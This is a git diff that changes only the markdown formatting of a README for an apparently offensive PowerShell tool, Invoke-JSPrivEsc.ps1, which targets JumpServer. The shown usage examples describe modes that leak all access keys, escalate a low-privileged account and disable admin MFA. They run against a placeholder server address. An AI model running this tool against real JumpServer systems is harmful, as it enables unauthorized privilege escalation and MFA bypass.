@@ -156,7 +156,7 @@ http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=cre
 
 ### Auto Mode
 
-- Mode-1: leak all keys, test them, pick the best one, then escalate
+- **Mode-1**: leak all keys, test them, pick the best one, then escalate
 ```powershell
  .\Invoke-JSPrivEsc.ps1 `
         -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
@@ -165,7 +165,7 @@ http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=cre
         -TargetUsername "Target_LOW_Privileged_ACCOUNT" #(it can your account again to self escalate the account)
 ```
 
-- Mode-2: Your account itself has MFA: supply its current OTP code
+- **Mode-2**: Your account itself has MFA: supply its current OTP code
 ```powershell
 .\Invoke-JSPrivEsc.ps1 `
         -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
@@ -175,7 +175,7 @@ http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=cre
         -TargetUsername "Target_LOW_Privileged_ACCOUNT"
 ```
 
-- Mode-3:  Admin MFA enabled, no MFA code available to you (Disable MFA)
+- **Mode-3**:  Admin MFA enabled, no MFA code available to you (Disable MFA)
 ```powershell
 .\Invoke-JSPrivEsc.ps1 `
         -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
